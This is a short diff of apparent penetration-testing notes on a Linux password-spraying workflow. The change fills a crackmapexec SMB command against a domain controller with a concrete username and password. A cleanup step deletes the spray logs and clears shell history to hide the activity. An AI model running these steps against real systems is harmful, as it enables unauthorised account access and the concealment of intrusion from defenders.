@@ -298,7 +298,7 @@ LINUX PASSWORD SPRAYING WORKFLOW
 │
 ├── 4. EXTRACT & VALIDATE
 │    ├── grep "VALID LOGIN" or grep '\[+\]'
-│    └── crackmapexec smb DC_IP -u <user> -p <pass>
+│    └── crackmapexec smb DC_IP -u forend -p Klmcargo2
 │
 └── 5. CLEANUP
      └── rm spray logs → clear history
